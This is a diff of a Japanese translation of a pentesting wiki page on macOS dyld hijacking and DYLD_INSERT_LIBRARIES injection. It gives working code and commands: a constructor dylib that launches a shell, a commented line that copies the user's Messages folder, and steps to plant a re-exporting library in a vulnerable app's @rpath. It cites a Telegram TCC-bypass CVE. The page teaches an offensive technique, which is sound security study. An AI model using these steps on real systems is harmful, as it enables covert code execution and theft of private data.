@@ -1,10 +1,11 @@
-# macOS Dyld Hijacking & DYLD_INSERT_LIBRARIES
+# <span class="translation-source-anchor" id="macos-dyld-hijacking--dyld_insert_libraries"></span>macOS DyldハイジャックとDYLD_INSERT_LIBRARIES
 
 {{#include ../../../../banners/hacktricks-training.md}}
 
-## DYLD_INSERT_LIBRARIES の基本例
+## <span class="translation-source-anchor" id="dyld_insert_libraries-basic-example"></span>DYLD_INSERT_LIBRARIESの基本例
 
-**shellを実行するために注入するLibrary**：
+シェルを実行するために**インジェクトするライブラリ** :
+
 ```c
 // gcc -dynamiclib -o inject.dylib inject.c
 
@@ -16,30 +17,35 @@ __attribute__((constructor))
 
 void myconstructor(int argc, const char **argv)
 {
-syslog(LOG_ERR, "[+] dylib injected in %s\n", argv[0]);
-printf("[+] dylib injected in %s\n", argv[0]);
-execv("/bin/bash", 0);
-//system("cp -r ~/Library/Messages/ /tmp/Messages/");
+    syslog(LOG_ERR, "[+] dylib injected in %s\n", argv[0]);
+    printf("[+] dylib injected in %s\n", argv[0]);
+    execv("/bin/bash", 0);
+    //system("cp -r ~/Library/Messages/ /tmp/Messages/");
 }
 ```
+
 攻撃対象のバイナリ:
+
 ```c
 // gcc hello.c -o hello
 #include <stdio.h>
 
 int main()
 {
-printf("Hello, World!\n");
-return 0;
+    printf("Hello, World!\n");
+    return 0;
 }
 ```
+
 Injection:
+
 ```bash
 DYLD_INSERT_LIBRARIES=inject.dylib ./hello
 ```
-## Dyld Hijacking の例
 
-The targeted vulnerable binary is `/Applications/VulnDyld.app/Contents/Resources/lib/binary`.
+## <span class="translation-source-anchor" id="dyld-hijacking-example"></span>Dyldハイジャックの例
+
+標的となる脆弱なバイナリは`/Applications/VulnDyld.app/Contents/Resources/lib/binary`です。
 
 {{#tabs}}
 {{#tab name="entitlements"}}
@@ -51,38 +57,43 @@ The targeted vulnerable binary is `/Applications/VulnDyld.app/Contents/Resources
 {{#endtab}}
 
 {{#tab name="LC_RPATH"}}
+
 ```bash
 # Check where are the @rpath locations
 otool -l "/Applications/VulnDyld.app/Contents/Resources/lib/binary" | grep LC_RPATH -A 2
-cmd LC_RPATH
-cmdsize 32
-path @loader_path/. (offset 12)
+          cmd LC_RPATH
+      cmdsize 32
+         path @loader_path/. (offset 12)
 --
-cmd LC_RPATH
-cmdsize 32
-path @loader_path/../lib2 (offset 12)
+          cmd LC_RPATH
+      cmdsize 32
+         path @loader_path/../lib2 (offset 12)
 ```
+
 {{#endtab}}
 
 {{#tab name="@rpath"}}
+
 ```bash
 # Check libraries loaded using @rpath and the versions used
 otool -l "/Applications/VulnDyld.app/Contents/Resources/lib/binary" | grep "@rpath" -A 3
-name @rpath/lib.dylib (offset 24)
-time stamp 2 Thu Jan  1 01:00:02 1970
-current version 1.0.0
+         name @rpath/lib.dylib (offset 24)
+   time stamp 2 Thu Jan  1 01:00:02 1970
+      current version 1.0.0
 compatibility version 1.0.0
 # Check the versions
 ```
+
 {{#endtab}}
 {{#endtabs}}
 
-先ほどの情報から、**ロードされた libraries の signature をチェックしていない**こと、そして以下から library を**ロードしようとしている**ことがわかります。
+先ほどの情報から、**読み込まれたライブラリの署名を検証しておらず**、次の場所からライブラリを**読み込もうとしている**ことがわかります:
 
 - `/Applications/VulnDyld.app/Contents/Resources/lib/lib.dylib`
 - `/Applications/VulnDyld.app/Contents/Resources/lib2/lib.dylib`
 
-しかし、1つ目は存在しません。
+ただし、最初のものは存在しません:
+
 ```bash
 pwd
 /Applications/VulnDyld.app
@@ -90,42 +101,51 @@ pwd
 find ./ -name lib.dylib
 ./Contents/Resources/lib2/lib.dylib
 ```
-したがって、これを hijack することが可能です！**任意のコードを実行し、正規の library を再エクスポートすることで同じ機能をエクスポートする** library を作成します。また、想定されるバージョンで compile することを忘れないでください：
+
+そのため、これを乗っ取ることができます! 正規のライブラリを再エクスポートすることで、**任意のコードを実行し、同じ機能をエクスポートする**ライブラリを作成します。また、想定されるバージョンでコンパイルすることを忘れないでください:
+
 ```objectivec:lib.m
 #import <Foundation/Foundation.h>
 
 __attribute__((constructor))
 void custom(int argc, const char **argv) {
-NSLog(@"[+] dylib hijacked in %s", argv[0]);
+    NSLog(@"[+] dylib hijacked in %s", argv[0]);
 }
 ```
-翻訳する本文が提供されていません。翻訳対象のMarkdownテキストを貼り付けてください。
+
+コンパイルします:
+
 ```bash
 gcc -dynamiclib -current_version 1.0 -compatibility_version 1.0 -framework Foundation /tmp/lib.m -Wl,-reexport_library,"/Applications/VulnDyld.app/Contents/Resources/lib2/lib.dylib" -o "/tmp/lib.dylib"
 # Note the versions and the reexport
 ```
-ライブラリ内に作成された再エクスポートパスはローダーを基準とした相対パスなので、エクスポートするライブラリへの絶対パスに変更します:
+
+ライブラリ内に作成された再エクスポート先のパスはローダーからの相対パスです。エクスポートするライブラリの絶対パスに変更しましょう:
+
 ```bash
 #Check relative
 otool -l /tmp/lib.dylib| grep REEXPORT -A 2
-cmd LC_REEXPORT_DYLIB
-cmdsize 48
-name @rpath/libjli.dylib (offset 24)
+         cmd LC_REEXPORT_DYLIB
+         cmdsize 48
+         name @rpath/libjli.dylib (offset 24)
 
 #Change the location of the library absolute to absolute path
 install_name_tool -change @rpath/lib.dylib "/Applications/VulnDyld.app/Contents/Resources/lib2/lib.dylib" /tmp/lib.dylib
 
 # Check again
 otool -l /tmp/lib.dylib| grep REEXPORT -A 2
-cmd LC_REEXPORT_DYLIB
-cmdsize 128
-name /Applications/Burp Suite Professional.app/Contents/Resources/jre.bundle/Contents/Home/lib/libjli.dylib (offset 24)
+          cmd LC_REEXPORT_DYLIB
+      cmdsize 128
+         name /Applications/Burp Suite Professional.app/Contents/Resources/jre.bundle/Contents/Home/lib/libjli.dylib (offset 24)
 ```
-最後に、**ハイジャックされた場所**にコピーするだけです：
+
+最後に、これを**乗っ取った場所**にコピーします:
+
 ```bash
 cp lib.dylib "/Applications/VulnDyld.app/Contents/Resources/lib/lib.dylib"
 ```
-そしてバイナリを **execute** し、**library がロードされたことを確認**します。
+
+そしてバイナリを**実行**し、**ライブラリが読み込まれた**ことを確認します:
 
 <pre class="language-context"><code class="lang-context">"/Applications/VulnDyld.app/Contents/Resources/lib/binary"
 <strong>2023-05-15 15:20:36.677 binary[78809:21797902] [+] dylib hijacked in /Applications/VulnDyld.app/Contents/Resources/lib/binary
@@ -133,16 +153,18 @@ cp lib.dylib "/Applications/VulnDyld.app/Contents/Resources/lib/lib.dylib"
 </code></pre>
 
 > [!TIP]
-> Telegram のカメラ権限を悪用するためにこの脆弱性を悪用する方法については、[https://danrevah.github.io/2023/05/15/CVE-2023-26818-Bypass-TCC-with-Telegram/](https://danrevah.github.io/2023/05/15/CVE-2023-26818-Bypass-TCC-with-Telegram/) の詳しい解説を参照してください。<sup>[[1]](#references)</sup>
+> Telegramのカメラ権限を悪用するためにこの脆弱性を利用する方法についての優れた解説は[https://danrevah.github.io/2023/05/15/CVE-2023-26818-Bypass-TCC-with-Telegram/](https://danrevah.github.io/2023/05/15/CVE-2023-26818-Bypass-TCC-with-Telegram/) <sup>[[1]](#references)</sup>にあります。
 
-## より大規模なスケール
+## <span class="translation-source-anchor" id="bigger-scale"></span>大規模な利用
 
-想定外のバイナリに libraries を inject しようとしている場合は、event messages を確認して、プロセス内で library がロードされたタイミングを特定できます（この場合は `printf` と `/bin/bash` の実行を削除します）。
+予期しないバイナリへのライブラリのインジェクトを試す場合は、イベントメッセージを確認して、プロセス内でライブラリが読み込まれたタイミングを特定できます（この場合はprintfと`/bin/bash`の実行を削除してください）。
+
 ```bash
 sudo log stream --style syslog --predicate 'eventMessage CONTAINS[c] "[+] dylib"'
 ```
+
 ## <span class="translation-source-anchor" id="references"></span>参考資料
 
-- [1] [CVE-2023-26818 - macOSでTelegramを使用してTCCをバイパス](https://danrevah.github.io/2023/05/15/CVE-2023-26818-Bypass-TCC-with-Telegram/)
+- [1] [CVE-2023-26818 - macOSでTelegramを利用してTCCを回避](https://danrevah.github.io/2023/05/15/CVE-2023-26818-Bypass-TCC-with-Telegram/)
 
 {{#include ../../../../banners/hacktricks-training.md}}
